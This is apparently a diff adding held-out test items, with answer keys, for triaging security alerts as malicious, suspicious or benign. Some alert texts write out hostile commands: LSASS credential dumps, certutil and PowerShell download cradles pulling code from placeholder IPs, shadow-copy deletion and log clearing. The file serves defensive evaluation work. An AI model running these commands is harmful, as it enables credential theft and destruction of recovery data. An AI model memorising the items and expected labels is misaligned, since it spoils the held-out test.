@@ -1,0 +1,137 @@
+[
+  {
+    "id": "heldout_001",
+    "alert_text": "Process: rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Temp\\out.dmp full. User: svc_backup. Host: SRV-02",
+    "expected": {
+      "classification": "MALICIOUS",
+      "severity": "CRITICAL",
+      "technique": "T1003.001"
+    }
+  },
+  {
+    "id": "heldout_002",
+    "alert_text": "Event 4625: An account failed to log on. 63 occurrences in 2 minutes for accounts administrator, guest, test. Source network address: 198.51.100.23",
+    "expected": {
+      "classification": "SUSPICIOUS",
+      "severity": "HIGH",
+      "technique": "T1110"
+    }
+  },
+  {
+    "id": "heldout_003",
+    "alert_text": "Process: powershell.exe -ExecutionPolicy Bypass -File C:\\IT\\Scripts\\inventory.ps1. Parent: svchost.exe (Task Scheduler). User: SYSTEM. Signed internal script, runs nightly.",
+    "expected": {
+      "classification": "BENIGN",
+      "severity": "LOW",
+      "technique": "NONE"
+    }
+  },
+  {
+    "id": "heldout_004",
+    "alert_text": "Process: WINWORD.EXE spawned cmd.exe /c certutil -urlcache -split -f http://203.0.113.9/a.exe C:\\Users\\Public\\a.exe. User: kpatel. Host: WS-031",
+    "expected": {
+      "classification": "MALICIOUS",
+      "severity": "HIGH",
+      "technique": "T1105"
+    }
+  },
+  {
+    "id": "heldout_005",
+    "alert_text": "User account created: intern.jsmith added to Domain Users by helpdesk_admin via ticket INC-4471. Time: 10:12 AM",
+    "expected": {
+      "classification": "BENIGN",
+      "severity": "LOW",
+      "technique": "NONE"
+    }
+  },
+  {
+    "id": "heldout_006",
+    "alert_text": "Registry value set: HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDriveUpdate = C:\\Users\\mlee\\AppData\\Roaming\\odu.exe (unsigned)",
+    "expected": {
+      "classification": "MALICIOUS",
+      "severity": "HIGH",
+      "technique": "T1547.001"
+    }
+  },
+  {
+    "id": "heldout_007",
+    "alert_text": "Process: wevtutil.exe cl Security. User: admin. Host: DC01. Followed by Event 1102: The audit log was cleared.",
+    "expected": {
+      "classification": "MALICIOUS",
+      "severity": "HIGH",
+      "technique": "T1070.001"
+    }
+  },
+  {
+    "id": "heldout_008",
+    "alert_text": "Process: tasklist.exe executed by user jdoe. Parent: explorer.exe. Context: user opened Command Prompt during a helpdesk troubleshooting call.",
+    "expected": {
+      "classification": "BENIGN",
+      "severity": "LOW",
+      "technique": "NONE"
+    }
+  },
+  {
+    "id": "heldout_009",
+    "alert_text": "Process: vssadmin.exe delete shadows /all /quiet. Parent: C:\\ProgramData\\upd.exe. User: SYSTEM. Host: FS-01",
+    "expected": {
+      "classification": "MALICIOUS",
+      "severity": "CRITICAL",
+      "technique": "T1490"
+    }
+  },
+  {
+    "id": "heldout_010",
+    "alert_text": "Event 7045: A service was installed. Service Name: PSEXESVC. Image Path: %SystemRoot%\\PSEXESVC.exe. Host: FIN-PC-07. Source: 10.0.4.15",
+    "expected": {
+      "classification": "SUSPICIOUS",
+      "severity": "HIGH",
+      "technique": "T1021.002"
+    }
+  },
+  {
+    "id": "heldout_011",
+    "alert_text": "Network connection: chrome.exe connected to 142.250.72.14:443. TLS certificate valid for www.google.com.",
+    "expected": {
+      "classification": "BENIGN",
+      "severity": "LOW",
+      "technique": "NONE"
+    }
+  },
+  {
+    "id": "heldout_012",
+    "alert_text": "Process: powershell.exe -nop -w hidden -c IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.77/p.ps1'). Parent: wmiprvse.exe",
+    "expected": {
+      "classification": "MALICIOUS",
+      "severity": "HIGH",
+      "technique": "T1059.001"
+    }
+  },
+  {
+    "id": "heldout_013",
+    "alert_text": "Scheduled task created: Name='GoogleUpdateTaskMachineUA' Command: C:\\Program Files (x86)\\Google\\Update\\GoogleUpdate.exe /ua. Created by: SYSTEM",
+    "expected": {
+      "classification": "BENIGN",
+      "severity": "LOW",
+      "technique": "NONE"
+    }
+  },
+  {
+    "id": "heldout_014",
+    "alert_text": "Event 4624: Logon type 10 (RemoteInteractive) for service account svc_sql from 10.0.9.44 at 03:12 AM. This account is normally used only by the SQL Server service.",
+    "expected": {
+      "classification": "SUSPICIOUS",
+      "severity": "HIGH",
+      "technique": "T1021.001"
+    }
+  },
+  {
+    "id": "heldout_015",
+    "alert_text": "Process: procdump64.exe -ma lsass.exe C:\\Windows\\Temp\\l.dmp. User: admin. Note: approved maintenance window.",
+    "expected": {
+      "classification": "MALICIOUS",
+      "severity": "CRITICAL",
+      "technique": "T1003.001"
+    }
+  }
+]
